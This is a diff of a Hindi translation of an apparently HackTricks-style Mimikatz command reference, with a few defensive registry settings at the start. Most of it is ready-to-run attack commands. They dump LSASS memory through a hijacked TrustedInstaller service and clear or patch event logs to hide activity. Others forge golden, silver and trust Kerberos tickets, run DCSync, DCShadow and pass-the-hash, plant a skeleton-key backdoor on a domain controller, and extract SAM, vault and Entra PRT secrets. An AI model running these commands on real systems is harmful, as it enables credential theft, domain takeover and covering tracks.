@@ -5,30 +5,30 @@
 
 **यह पेज [adsecurity.org](https://adsecurity.org/?page_id=1821) के एक पेज पर आधारित है**। अधिक जानकारी के लिए मूल पेज देखें!<sup>[[3]](#references)</sup>
 
-## LM और मेमोरी में Clear-Text
+## <span class="translation-source-anchor" id="lm-and-clear-text-in-memory"></span>मेमोरी में LM और स्पष्ट-पाठ
 
-Windows 8.1 और Windows Server 2012 R2 के बाद से, credentials की चोरी से सुरक्षा के लिए महत्वपूर्ण उपाय लागू किए गए हैं:
+Windows 8.1 और Windows Server 2012 R2 से आगे, क्रेडेंशियल चोरी से बचाव के लिए महत्वपूर्ण उपाय लागू किए गए हैं:
 
-- **LM hashes और plain-text passwords** अब सुरक्षा बढ़ाने के लिए मेमोरी में संग्रहीत नहीं किए जाते। Digest Authentication को बंद करने के लिए एक विशिष्ट registry setting, _HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest "UseLogonCredential"_, को `0` के DWORD मान पर कॉन्फ़िगर करना आवश्यक है। इससे यह सुनिश्चित होता है कि LSASS में "clear-text" passwords cache न हों।
+- सुरक्षा बढ़ाने के लिए **LM हैश और सादे-पाठ वाले पासवर्ड** अब मेमोरी में संग्रहीत नहीं किए जाते। Digest Authentication को अक्षम करने के लिए, एक विशिष्ट रजिस्ट्री सेटिंग _HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest "UseLogonCredential"_ को DWORD मान `0` पर कॉन्फ़िगर करना आवश्यक है, ताकि LSASS में "स्पष्ट-पाठ" वाले पासवर्ड कैश न हों।
 
-- **LSA Protection** को Local Security Authority (LSA) process को अनधिकृत memory reading और code injection से बचाने के लिए प्रस्तुत किया गया है। इसके लिए LSASS को protected process के रूप में चिह्नित किया जाता है। LSA Protection को सक्रिय करने के लिए:
-  1. _HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa_ में registry बदलकर `RunAsPPL` को `dword:00000001` पर सेट करें।
-  2. ऐसा Group Policy Object (GPO) लागू करें जो प्रबंधित devices पर इस registry बदलाव को लागू करे।
+- **LSA Protection** को Local Security Authority (LSA) प्रक्रिया को अनधिकृत मेमोरी रीडिंग और कोड इंजेक्शन से बचाने के लिए पेश किया गया है। यह LSASS को एक संरक्षित प्रक्रिया के रूप में चिह्नित करके किया जाता है। LSA Protection को सक्रिय करने के लिए:
+  1. _HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa_ पर रजिस्ट्री में बदलाव करके `RunAsPPL` को `dword:00000001` पर सेट करें।
+  2. प्रबंधित उपकरणों पर यह रजिस्ट्री परिवर्तन लागू करने वाला Group Policy Object (GPO) लागू करें।
 
-इन सुरक्षा उपायों के बावजूद, Mimikatz जैसे tools विशिष्ट drivers का उपयोग करके LSA Protection को bypass कर सकते हैं, हालांकि ऐसी गतिविधियां event logs में दर्ज होने की संभावना है।
+इन सुरक्षा उपायों के बावजूद, Mimikatz जैसे टूल विशिष्ट ड्राइवरों का उपयोग करके LSA Protection को दरकिनार कर सकते हैं, हालांकि ऐसी गतिविधियां इवेंट लॉग में दर्ज होने की संभावना है।
 
-आधुनिक workstations पर यह और भी महत्वपूर्ण है, क्योंकि **Windows 11 22H2+ और Windows Server 2025 के domain-joined, non-DC systems पर Credential Guard अक्सर default रूप से enabled होता है**, जबकि **नए Windows 11 22H2+ installs पर LSASS-as-PPL default रूप से enabled होता है**। व्यवहार में, इसका अर्थ है कि `sekurlsa::logonpasswords` से अक्सर पुराने tradecraft की अपेक्षा कम सामग्री मिलती है और operators तेजी से **offline minidumps**, **Kerberos key extraction (`sekurlsa::ekeys`)**, या **CloudAP/PRT-oriented modules** की ओर बढ़ते हैं। सुरक्षा उपायों के बारे में जानने के लिए [Windows credentials protections](credentials-protections.md) देखें।
+आधुनिक वर्कस्टेशन पर यह और भी महत्वपूर्ण है, क्योंकि **Windows 11 22H2+ और Windows Server 2025 के डोमेन से जुड़े, गैर-DC सिस्टम पर Credential Guard डिफ़ॉल्ट रूप से सक्षम होता है**, जबकि **नए Windows 11 22H2+ इंस्टॉल पर LSASS-as-PPL डिफ़ॉल्ट रूप से सक्षम होता है**। व्यवहार में, इसका अर्थ है कि `sekurlsa::logonpasswords` से अक्सर पुराने तरीकों की अपेक्षा कम जानकारी मिलती है और ऑपरेटर तेजी से **ऑफ़लाइन मिनीडंप**, **Kerberos कुंजी निष्कर्षण (`sekurlsa::ekeys`)**, या **CloudAP/PRT-केंद्रित मॉड्यूल** की ओर रुख करते हैं। सुरक्षा के लिए, [Windows क्रेडेंशियल सुरक्षा](credentials-protections.md) देखें।
 
-### SeDebugPrivilege हटाए जाने का प्रतिकार
+### <span class="translation-source-anchor" id="counteracting-sedebugprivilege-removal"></span>SeDebugPrivilege हटाए जाने का प्रतिकार
 
-Administrators के पास आम तौर पर SeDebugPrivilege होता है, जिससे वे programs को debug कर सकते हैं। अनधिकृत memory dumps रोकने के लिए इस privilege को सीमित किया जा सकता है। Attackers अक्सर मेमोरी से credentials निकालने के लिए इस तकनीक का उपयोग करते हैं। हालांकि, यह privilege हटाए जाने के बाद भी, TrustedInstaller account customized service configuration का उपयोग करके memory dumps ले सकता है:
+आमतौर पर व्यवस्थापकों के पास SeDebugPrivilege होता है, जिससे वे प्रोग्रामों को डिबग कर सकते हैं। अनधिकृत मेमोरी डंप रोकने के लिए इस विशेषाधिकार को प्रतिबंधित किया जा सकता है; हमलावर मेमोरी से क्रेडेंशियल निकालने के लिए अक्सर इस तकनीक का उपयोग करते हैं। हालांकि, यह विशेषाधिकार हटा दिए जाने पर भी, TrustedInstaller खाता अनुकूलित सेवा कॉन्फ़िगरेशन का उपयोग करके मेमोरी डंप कर सकता है:
 
 ```bash
 sc config TrustedInstaller binPath= "C:\\Users\\Public\\procdump64.exe -accepteula -ma lsass.exe C:\\Users\\Public\\lsass.dmp"
 sc start TrustedInstaller
 ```
 
-इससे `lsass.exe` की memory को file में dump किया जा सकता है, जिसका credentials निकालने के लिए किसी दूसरे system पर analysis किया जा सकता है:
+इससे `lsass.exe` की मेमोरी को फ़ाइल में डंप किया जा सकता है, जिसका बाद में किसी अन्य सिस्टम पर विश्लेषण करके क्रेडेंशियल निकाले जा सकते हैं:
 
 ```
 # privilege::debug
@@ -36,58 +36,58 @@ sc start TrustedInstaller
 # sekurlsa::logonpasswords
 ```
 
-## Mimikatz विकल्प
+## <span class="translation-source-anchor" id="mimikatz-options"></span>Mimikatz विकल्प
 
-Mimikatz में Event log tampering में दो मुख्य कार्रवाइयाँ शामिल हैं: event logs साफ़ करना और नए events की logging रोकने के लिए Event service को patch करना। इन कार्रवाइयों के लिए commands नीचे दी गई हैं:
+Mimikatz में इवेंट लॉग के साथ छेड़छाड़ के दो मुख्य तरीके हैं: इवेंट लॉग साफ़ करना और नई घटनाओं की लॉगिंग रोकने के लिए Event सेवा को पैच करना। इन कार्यों के लिए कमांड नीचे दिए गए हैं:
 
-#### Event Logs साफ़ करना
+#### <span class="translation-source-anchor" id="clearing-event-logs"></span>इवेंट लॉग साफ़ करना
 
-Mimikatz में `event::clear` उपलब्ध है। यह चुने गए classic log के लिए Windows event-log clearing API को call करता है। Default `Security` है; `/log:` किसी दूसरे log को चुनता है, और इसे साफ़ करने के लिए caller के पास आवश्यक अधिकार होने चाहिए। यह `event::drop` जैसा नहीं है, जो नए records लिखे जाने से रोकने की कोशिश करता है।<sup>[[4]](#references)</sup>
+Mimikatz में `event::clear` कमांड उपलब्ध है। यह चुने गए क्लासिक लॉग के लिए Windows इवेंट-लॉग साफ़ करने वाला API कॉल करता है। डिफ़ॉल्ट रूप से `Security` चुना जाता है; `/log:` किसी अन्य लॉग को चुनता है, और इसे साफ़ करने के लिए कॉलर के पास आवश्यक अधिकार होने चाहिए। यह `event::drop` जैसा नहीं है, जो नए रिकॉर्ड लिखे जाने से रोकने की कोशिश करता है।<sup>[[4]](#references)</sup>
 
 ```bash
 mimikatz "event::clear /log:Security" exit
 ```
 
-#### Experimental Feature: Event Service को पैच करना
+#### <span class="translation-source-anchor" id="experimental-feature-patching-the-event-service"></span>प्रायोगिक सुविधा: Event Service में पैच लगाना
 
-- **Command**: `event::drop`
-- यह experimental command, Event Logging Service के व्यवहार को संशोधित करने के लिए बनाया गया है, जिससे वह नए events रिकॉर्ड करना प्रभावी रूप से बंद कर देता है।
+- **कमांड**: `event::drop`
+- यह प्रायोगिक कमांड Event Logging Service के व्यवहार में बदलाव करने के लिए बनाई गई है, जिससे यह प्रभावी रूप से नए इवेंट रिकॉर्ड नहीं कर पाती।
 - उदाहरण: `mimikatz "privilege::debug" "event::drop" exit`
 
-- `privilege::debug` command यह सुनिश्चित करता है कि Mimikatz के पास system services को संशोधित करने के लिए आवश्यक privileges हों।
-- इसके बाद `event::drop` command Event Logging service को पैच करता है।
+- `privilege::debug` कमांड यह सुनिश्चित करती है कि Mimikatz को सिस्टम सेवाओं में बदलाव करने के लिए आवश्यक विशेषाधिकार प्राप्त हों।
+- इसके बाद `event::drop` कमांड Event Logging service में पैच लगाती है।
 
-### Kerberos Ticket Attacks
+### <span class="translation-source-anchor" id="kerberos-ticket-attacks"></span>Kerberos टिकट हमले
 
-नीचे दिए गए commands को syntax के त्वरित संदर्भ के रूप में इस्तेमाल करें। [golden tickets](../active-directory-methodology/golden-ticket.md), [silver tickets](../active-directory-methodology/silver-ticket.md), [diamond tickets](../active-directory-methodology/diamond-ticket.md), और [over-pass-the-hash / pass-the-key](../active-directory-methodology/over-pass-the-hash-pass-the-key.md) के लिए समर्पित pages में अद्यतन AES/PAC/opsec संबंधी बारीकियाँ दी गई हैं।
+सिंटैक्स की त्वरित याद दिलाने के लिए नीचे दिए गए कमांड इस्तेमाल करें। [गोल्डन टिकट](../active-directory-methodology/golden-ticket.md), [सिल्वर टिकट](../active-directory-methodology/silver-ticket.md), [डायमंड टिकट](../active-directory-methodology/diamond-ticket.md) और [ओवर-पास-द-हैश / पास-द-की](../active-directory-methodology/over-pass-the-hash-pass-the-key.md) के लिए समर्पित पृष्ठों में AES/PAC/opsec की नवीनतम बारीकियाँ दी गई हैं।
 
-### Golden Ticket बनाना
+### <span class="translation-source-anchor" id="golden-ticket-creation"></span>गोल्डन टिकट बनाना
 
-Golden Ticket, पूरे domain में access impersonation की सुविधा देता है। मुख्य command और parameters:
+गोल्डन टिकट पूरे डोमेन में किसी और की पहचान अपनाकर पहुँच प्रदान करता है। मुख्य कमांड और पैरामीटर:
 
-- Command: `kerberos::golden`
+- कमांड: `kerberos::golden`
 - Parameters:
-  - `/domain`: Domain का नाम।
-  - `/sid`: Domain का Security Identifier (SID)।
-  - `/user`: Impersonate करने के लिए username।
-  - `/krbtgt`: Domain के KDC service account का NTLM hash।
-  - `/ptt`: Ticket को सीधे memory में inject करता है।
-  - `/ticket`: Ticket को बाद में इस्तेमाल करने के लिए सहेजता है।
+  - `/domain`: डोमेन का नाम।
+  - `/sid`: डोमेन का सुरक्षा पहचानकर्ता (SID)।
+  - `/user`: वह उपयोगकर्ता नाम जिसकी पहचान अपनानी है।
+  - `/krbtgt`: डोमेन के KDC सेवा खाते का NTLM हैश।
+  - `/ptt`: टिकट को सीधे मेमोरी में इंजेक्ट करता है।
+  - `/ticket`: टिकट को बाद में उपयोग के लिए सहेजता है।
 
-उदाहरण:
+Example:
 
 ```bash
 mimikatz "kerberos::golden /user:admin /domain:example.com /sid:S-1-5-21-123456789-123456789-123456789 /krbtgt:ntlmhash /ptt" exit
 ```
 
-### Silver Ticket Creation
+### <span class="translation-source-anchor" id="silver-ticket-creation"></span>सिल्वर टिकट बनाना
 
-Silver Tickets विशिष्ट services तक access देते हैं। मुख्य command और parameters:
+सिल्वर टिकट विशिष्ट सेवाओं तक पहुँच प्रदान करते हैं। मुख्य कमांड और पैरामीटर:
 
-- Command: Golden Ticket के समान, लेकिन विशिष्ट services को target करता है।
+- कमांड: गोल्डन टिकट के समान, लेकिन विशिष्ट सेवाओं को लक्षित करता है।
 - Parameters:
-  - `/service`: Target करने वाली service (जैसे, cifs, http)।
-  - अन्य parameters Golden Ticket के समान।
+  - `/service`: लक्षित सेवा (जैसे, cifs, http)।
+  - अन्य पैरामीटर गोल्डन टिकट के समान हैं।
 
 Example:
 
@@ -95,40 +95,40 @@ Example:
 mimikatz "kerberos::golden /user:user /domain:example.com /sid:S-1-5-21-123456789-123456789-123456789 /target:service.example.com /service:cifs /rc4:ntlmhash /ptt" exit
 ```
 
-### Trust Ticket Creation
+### <span class="translation-source-anchor" id="trust-ticket-creation"></span>ट्रस्ट टिकट बनाना
 
-Trust Ticket का उपयोग trust relationships का लाभ उठाकर domains के बीच resources तक पहुँचने के लिए किया जाता है। मुख्य command और parameters:
+ट्रस्ट टिकट का उपयोग ट्रस्ट संबंधों का लाभ उठाकर डोमेन के बीच संसाधनों तक पहुँचने के लिए किया जाता है। मुख्य कमांड और पैरामीटर:
 
-- Command: Golden Ticket के समान, लेकिन trust relationships के लिए।
+- कमांड: गोल्डन टिकट जैसा, लेकिन ट्रस्ट संबंधों के लिए।
 - Parameters:
-  - `/target`: Target domain का FQDN।
-  - `/rc4`: Trust account का NTLM hash।
+  - `/target`: लक्ष्य डोमेन का FQDN।
+  - `/rc4`: ट्रस्ट खाते का NTLM हैश।
 
-उदाहरण:
+Example:
 
 ```bash
 mimikatz "kerberos::golden /domain:child.example.com /sid:S-1-5-21-123456789-123456789-123456789 /sids:S-1-5-21-987654321-987654321-987654321-519 /rc4:ntlmhash /user:admin /service:krbtgt /target:parent.example.com /ptt" exit
 ```
 
-### अतिरिक्त Kerberos कमांड
+### <span class="translation-source-anchor" id="additional-kerberos-commands"></span>अतिरिक्त Kerberos कमांड
 
-- **Tickets की सूची बनाना**:
+- **टिकट सूचीबद्ध करना**:
 
   - कमांड: `kerberos::list`
-  - मौजूदा user session के सभी Kerberos tickets की सूची दिखाता है।
+  - वर्तमान उपयोगकर्ता सत्र के सभी Kerberos टिकट सूचीबद्ध करता है।
 
-- **Pass the Cache**: `kerberos::ptc` MIT/Heimdal `.ccache` file पढ़ता है, `.kirbi` file नहीं। File path को positional argument के रूप में दें: `mimikatz "kerberos::ptc C:\Temp\user.ccache" exit`।<sup>[[5]](#references)</sup>
+- **कैश पास करना**: `kerberos::ptc` MIT/Heimdal की `.ccache` फ़ाइल पढ़ता है, **न कि** `.kirbi` फ़ाइल। फ़ाइल पथ को पोज़िशनल आर्ग्युमेंट के रूप में दें: `mimikatz "kerberos::ptc C:\Temp\user.ccache" exit`।<sup>[[5]](#references)</sup>
 
-- **Pass the Ticket**: `kerberos::ptt` `.kirbi` file या ऐसी files वाली directory पढ़ता है। इसमें भी `/ticket:` के बजाय positional path दिया जाता है: `mimikatz "kerberos::ptt C:\Temp\ticket.kirbi" exit`। व्यापक workflow के लिए [Pass the Ticket](../active-directory-methodology/pass-the-ticket.md) देखें।<sup>[[6]](#references)</sup>
+- **टिकट पास करना**: `kerberos::ptt` `.kirbi` फ़ाइल या ऐसी फ़ाइलों वाली डायरेक्टरी पढ़ता है। यह पोज़िशनल पथ भी स्वीकार करता है, `/ticket:` नहीं: `mimikatz "kerberos::ptt C:\Temp\ticket.kirbi" exit`। व्यापक कार्यप्रवाह के लिए [टिकट पास करना](../active-directory-methodology/pass-the-ticket.md) देखें।<sup>[[6]](#references)</sup>
 
-- **Tickets हटाना**:
+- **टिकट मिटाना**:
   - कमांड: `kerberos::purge`
-  - Session से सभी Kerberos tickets हटाता है।
-  - Conflicts से बचने के लिए ticket manipulation कमांड इस्तेमाल करने से पहले उपयोगी है।
+  - सत्र से सभी Kerberos टिकट मिटाता है।
+  - टिकट में हेरफेर करने वाले कमांड इस्तेमाल करने से पहले टकराव से बचने के लिए उपयोगी।
 
-### Over-Pass-the-Hash / Pass-the-Key
+### <span class="translation-source-anchor" id="over-pass-the-hash--pass-the-key"></span>ओवर-पास-द-हैश / पास-द-की
 
-अगर `RC4` disabled है या भरोसेमंद नहीं है, तो Mimikatz केवल NT hash का उपयोग करने के बजाय **AES128/AES256 Kerberos keys** को मौजूदा logon session में patch कर सकता है। आधुनिक domains के लिए यह आमतौर पर `sekurlsa::pth` को केवल NTLM तक सीमित मानने से बेहतर है।<sup>[[1]](#references)</sup>
+अगर `RC4` अक्षम है या भरोसेमंद नहीं है, तो Mimikatz केवल NT हैश इस्तेमाल करने के बजाय **AES128/AES256 Kerberos कुंजियों** को मौजूदा लॉगऑन सत्र में पैच कर सकता है। आधुनिक डोमेन में यह आमतौर पर `sekurlsa::pth` को केवल NTLM तक सीमित मानने से बेहतर विकल्प है।<sup>[[1]](#references)</sup>
 
 ```bash
 mimikatz "privilege::debug" "sekurlsa::ekeys" exit
@@ -136,100 +136,100 @@ mimikatz "sekurlsa::pth /user:svc_sql /domain:corp.local /aes256:<AES256_HEX> /r
 mimikatz "sekurlsa::pth /user:administrator /domain:corp.local /ntlm:<NT_HASH> /impersonate" exit
 ```
 
-`/impersonate` नया console शुरू करने के बजाय मौजूदा process का फिर से उपयोग करता है। यह तब उपयोगी है जब आप उसी context में तुरंत `lsadump::dcsync` जैसे commands चलाना चाहते हैं।
+`/impersonate` नया कंसोल शुरू करने के बजाय मौजूदा प्रक्रिया का फिर से उपयोग करता है। यह तब सुविधाजनक है, जब आप उसी संदर्भ में तुरंत `lsadump::dcsync` जैसे कमांड चलाना चाहते हैं।
 
-### Active Directory में छेड़छाड़
+### <span class="translation-source-anchor" id="active-directory-tampering"></span>Active Directory में छेड़छाड़
 
-- **DCShadow**: AD object में बदलाव करने के लिए किसी machine को अस्थायी रूप से DC की तरह काम करने दें। [DCShadow](../active-directory-methodology/dcshadow.md) देखें।
+- **DCShadow**: AD ऑब्जेक्ट में हेरफेर के लिए अस्थायी रूप से किसी मशीन को DC की तरह काम करने दें। [DCShadow](../active-directory-methodology/dcshadow.md) देखें।
 
   - `mimikatz "lsadump::dcshadow /object:targetObject /attribute:attributeName /value:newValue" exit`
 
-- **DCSync**: Password data का अनुरोध करने के लिए DC की नकल करें। [DCSync](../active-directory-methodology/dcsync.md) देखें।
+- **DCSync**: पासवर्ड डेटा का अनुरोध करने के लिए DC की नकल करें। [DCSync](../active-directory-methodology/dcsync.md) देखें।
   - `mimikatz "lsadump::dcsync /user:targetUser /domain:targetDomain" exit`
 
-### Credentials तक पहुँच
+### <span class="translation-source-anchor" id="credential-access"></span>क्रेडेंशियल तक पहुँच
 
-- **LSADUMP::LSA**: LSA से credentials निकालें।
+- **LSADUMP::LSA**: LSA से क्रेडेंशियल निकालें।
 
   - `mimikatz "lsadump::lsa /inject" exit`
 
-- **LSADUMP::NetSync**: Computer account के password data का उपयोग करके DC का impersonation करें।
+- **LSADUMP::NetSync**: कंप्यूटर खाते के पासवर्ड डेटा का उपयोग करके DC का प्रतिरूपण करें।
 
-  - _मूल संदर्भ में NetSync के लिए कोई विशिष्ट command नहीं दी गई है।_
+  - _मूल संदर्भ में NetSync के लिए कोई विशिष्ट कमांड नहीं दिया गया है।_
 
-- **LSADUMP::SAM**: Local SAM database तक पहुँचें।
+- **LSADUMP::SAM**: स्थानीय SAM डेटाबेस तक पहुँचें।
 
   - `mimikatz "lsadump::sam" exit`
 
-- **LSADUMP::Secrets**: Registry में संग्रहित secrets को decrypt करें।
+- **LSADUMP::Secrets**: रजिस्ट्री में संग्रहीत सीक्रेट डिक्रिप्ट करें।
 
   - `mimikatz "lsadump::secrets" exit`
 
-- **LSADUMP::SetNTLM**: किसी user के लिए नया NTLM hash सेट करें।
+- **LSADUMP::SetNTLM**: किसी उपयोगकर्ता के लिए नया NTLM हैश सेट करें।
 
   - `mimikatz "lsadump::setntlm /user:targetUser /ntlm:newNtlmHash" exit`
 
-- **LSADUMP::Trust**: Trust authentication की जानकारी प्राप्त करें।
+- **LSADUMP::Trust**: ट्रस्ट प्रमाणीकरण जानकारी प्राप्त करें।
   - `mimikatz "lsadump::trust" exit`
 
-### Cloud credentials / Entra ID
+### <span class="translation-source-anchor" id="cloud-credentials--entra-id"></span>क्लाउड क्रेडेंशियल / Entra ID
 
-**Entra ID** या **hybrid-joined** hosts पर, `sekurlsa::cloudap` LSASS से cache किया गया **Primary Refresh Token (PRT)** material दिखा सकता है। इसका `ProofOfPossesionKey.KeyValue` DPAPI-संरक्षित session-key blob है, पहले से decrypt की गई key नहीं।<sup>[[7]](#references)[[8]](#references)</sup> `/unprotect` का उपयोग करने के लिए, `SYSTEM` के रूप में `dpapi::cloudapkd` चलाएँ (उदाहरण के लिए, elevated Mimikatz session से `token::elevate` चलाकर), या पहले `sekurlsa::dpapi` से Mimikatz का key cache भरें। केवल `privilege::debug` चलाने से DPAPI caller context नहीं बदलता।<sup>[[8]](#references)</sup>
+**Entra ID** या **हाइब्रिड-जॉइन** किए गए होस्ट पर, `sekurlsa::cloudap` LSASS से कैश की गई **प्राइमरी रिफ़्रेश टोकन (PRT)** सामग्री उजागर कर सकता है। इसका `ProofOfPossesionKey.KeyValue` DPAPI-संरक्षित सेशन-की ब्लॉब है, पहले से डिक्रिप्ट की गई कुंजी नहीं।<sup>[[7]](#references)[[8]](#references)</sup> `/unprotect` का उपयोग करने के लिए, `dpapi::cloudapkd` को `SYSTEM` के रूप में चलाएँ (उदाहरण के लिए, उन्नत Mimikatz सेशन से `token::elevate`), या पहले `sekurlsa::dpapi` से Mimikatz का की कैश भरें। अकेले `privilege::debug` DPAPI कॉलर कॉन्टेक्स्ट को नहीं बदलता।<sup>[[8]](#references)</sup>
 
 ```bash
 mimikatz "privilege::debug" "sekurlsa::cloudap" "token::elevate" "dpapi::cloudapkd /keyvalue:<KEYVALUE> /unprotect" exit
 mimikatz "dpapi::cloudapkd /context:<CONTEXT> /derivedkey:<DERIVED_KEY> /prt:<PRT>" exit
 ```
 
-पहले command से **matching** `Context` और `Derived Key` को दूसरे command में कॉपी करें; अगर कोई context नहीं दिया जाता है, तो Mimikatz नया context बनाता है। TPM-protected key के लिए भी, Mimikatz मूल device पर TPM का इस्तेमाल करके signing key derive कर सकता है। Clear key को export करना ज़रूरी नहीं है, लेकिन derived-key का सफल परिणाम browser cookie पर sign कर सकता है।<sup>[[7]](#references)</sup>
+पहले कमांड से **मेल खाता हुआ** `Context` और `Derived Key` दूसरे में कॉपी करें; संदर्भ न दिए जाने पर Mimikatz नया संदर्भ बनाता है। TPM-संरक्षित कुंजी के मामले में भी, Mimikatz मूल डिवाइस पर TPM का उपयोग करके साइनिंग कुंजी प्राप्त कर सकता है। साफ़ कुंजी को निर्यात करना आवश्यक नहीं है, लेकिन सफलतापूर्वक प्राप्त की गई डिराइव्ड-की का परिणाम ब्राउज़र कुकी पर हस्ताक्षर कर सकता है।<sup>[[7]](#references)</sup>
 
-अकेली PRT string पर्याप्त नहीं है, क्योंकि Microsoft Entra को उससे जुड़ी session key के possession का proof चाहिए।<sup>[[9]](#references)</sup> अन्य master-key विकल्पों के लिए [DPAPI key recovery](../windows-local-privilege-escalation/dpapi-extracting-passwords.md) देखें और cloud-side chain के लिए [Pass the PRT](https://cloud.hacktricks.wiki/en/pentesting-cloud/azure-security/az-lateral-movement-cloud-on-prem/pass-the-prt.html) देखें।
+केवल PRT स्ट्रिंग पर्याप्त नहीं है, क्योंकि Microsoft Entra को संबंधित सेशन कुंजी के स्वामित्व का प्रमाण चाहिए।<sup>[[9]](#references)</sup> अन्य मास्टर-की विकल्पों के लिए [DPAPI कुंजी रिकवरी](../windows-local-privilege-escalation/dpapi-extracting-passwords.md) और क्लाउड-साइड प्रक्रिया के लिए [PRT पास करना](https://cloud.hacktricks.wiki/en/pentesting-cloud/azure-security/az-lateral-movement-cloud-on-prem/pass-the-prt.html) देखें।
 
-### विविध
+### <span class="translation-source-anchor" id="miscellaneous"></span>विविध
 
-- **MISC::Skeleton**: DC पर LSASS में backdoor inject करें।
+- **MISC::Skeleton**: DC पर LSASS में बैकडोर डालें।
   - `mimikatz "privilege::debug" "misc::skeleton" exit`
 
-### Privilege Escalation
+### <span class="translation-source-anchor" id="privilege-escalation"></span>विशेषाधिकारों में वृद्धि
 
-- **PRIVILEGE::Backup**: Backup rights प्राप्त करें।
+- **PRIVILEGE::Backup**: बैकअप अधिकार प्राप्त करें।
 
   - `mimikatz "privilege::backup" exit`
 
-- **PRIVILEGE::Debug**: Debug privileges प्राप्त करें।
+- **PRIVILEGE::Debug**: डीबग विशेषाधिकार प्राप्त करें।
   - `mimikatz "privilege::debug" exit`
 
-### Credential Dumping
+### <span class="translation-source-anchor" id="credential-dumping"></span>क्रेडेंशियल डंप करना
 
-- **SEKURLSA::LogonPasswords**: लॉग-इन किए गए users के credentials दिखाएँ।
+- **SEKURLSA::LogonPasswords**: लॉग-इन उपयोगकर्ताओं के क्रेडेंशियल दिखाएँ।
 
   - `mimikatz "sekurlsa::logonpasswords" exit`
 
-- **SEKURLSA::Tickets**: Memory से Kerberos tickets निकालें।
+- **SEKURLSA::Tickets**: मेमोरी से Kerberos टिकट निकालें।
   - `mimikatz "sekurlsa::tickets /export" exit`
 
-### SID और Token में बदलाव
+### <span class="translation-source-anchor" id="sid-and-token-manipulation"></span>SID और टोकन में हेरफेर
 
 - **SID::add/modify**: SID और SIDHistory बदलें।
 
   - जोड़ें: `mimikatz "sid::add /user:targetUser /sid:newSid" exit`
-  - बदलें: _मूल context में बदलने के लिए कोई विशिष्ट command नहीं है।_
+  - संशोधित करें: _मूल संदर्भ में संशोधन के लिए कोई विशिष्ट कमांड नहीं है।_
 
-- **TOKEN::Elevate**: Tokens impersonate करें।
+- **TOKEN::Elevate**: टोकन का प्रतिरूपण करें।
   - `mimikatz "token::elevate /domainadmin" exit`
 
-### Terminal Services
+### <span class="translation-source-anchor" id="terminal-services"></span>टर्मिनल सेवाएँ
 
-- **TS::MultiRDP**: एक से अधिक RDP sessions की अनुमति दें।
+- **TS::MultiRDP**: कई RDP सत्रों की अनुमति दें।
 
   - `mimikatz "ts::multirdp" exit`
 
-- **TS::Sessions**: TS/RDP sessions की सूची दिखाएँ।
-  - _मूल context में TS::Sessions के लिए कोई विशिष्ट command नहीं दिया गया है।_
+- **TS::Sessions**: TS/RDP सत्रों की सूची बनाएँ।
+  - _मूल संदर्भ में TS::Sessions के लिए कोई विशिष्ट कमांड नहीं दिया गया है।_
 
-### Vault
+### <span class="translation-source-anchor" id="vault"></span>वॉल्ट
 
-- Windows Vault से passwords निकालें।
+- Windows Vault से पासवर्ड निकालें।
   - `mimikatz "vault::cred /patch" exit`
 
 
@@ -237,13 +237,13 @@ mimikatz "dpapi::cloudapkd /context:<CONTEXT> /derivedkey:<DERIVED_KEY> /prt:<PR
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [The Hacker Tools – Mimikatz modules](https://tools.thehacker.recipes/mimikatz/modules/)
-- [2] [Synacktiv – WHFB और Entra ID: अपने नए cache flow से मिलें](https://www.synacktiv.com/en/publications/whfb-and-entra-id-say-hello-to-your-new-cache-flow)
-- [3] [Mimikatz command reference](https://adsecurity.org/?page_id=1821)
-- [4] [Mimikatz event module source](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/kuhl_m_event.c)
-- [5] [Mimikatz ccache module source](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/kerberos/kuhl_m_kerberos_ccache.c)
-- [6] [Mimikatz Kerberos module source](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/kerberos/kuhl_m_kerberos.c)
-- [7] [Mimikatz CloudAP DPAPI implementation](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/dpapi/packages/kuhl_m_dpapi_cloudap.c)
-- [8] [Primary Refresh Token के बारे में और गहराई से जानें](https://dirkjanm.io/digging-further-into-the-primary-refresh-token/)
-- [9] [Microsoft Entra Primary Refresh Token protection](https://learn.microsoft.com/en-us/entra/identity/devices/concept-primary-refresh-token)
+- [1] [द हैकर टूल्स – Mimikatz मॉड्यूल](https://tools.thehacker.recipes/mimikatz/modules/)
+- [2] [Synacktiv – WHFB और Entra ID: अपने नए कैश फ़्लो से मिलें](https://www.synacktiv.com/en/publications/whfb-and-entra-id-say-hello-to-your-new-cache-flow)
+- [3] [Mimikatz कमांड संदर्भ](https://adsecurity.org/?page_id=1821)
+- [4] [Mimikatz इवेंट मॉड्यूल स्रोत](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/kuhl_m_event.c)
+- [5] [Mimikatz ccache मॉड्यूल स्रोत](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/kerberos/kuhl_m_kerberos_ccache.c)
+- [6] [Mimikatz Kerberos मॉड्यूल स्रोत](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/kerberos/kuhl_m_kerberos.c)
+- [7] [Mimikatz CloudAP DPAPI कार्यान्वयन](https://github.com/gentilkiwi/mimikatz/blob/master/mimikatz/modules/dpapi/packages/kuhl_m_dpapi_cloudap.c)
+- [8] [Primary Refresh Token की और गहराई से पड़ताल](https://dirkjanm.io/digging-further-into-the-primary-refresh-token/)
+- [9] [Microsoft Entra Primary Refresh Token सुरक्षा](https://learn.microsoft.com/en-us/entra/identity/devices/concept-primary-refresh-token)
 {{#include ../../banners/hacktricks-training.md}}
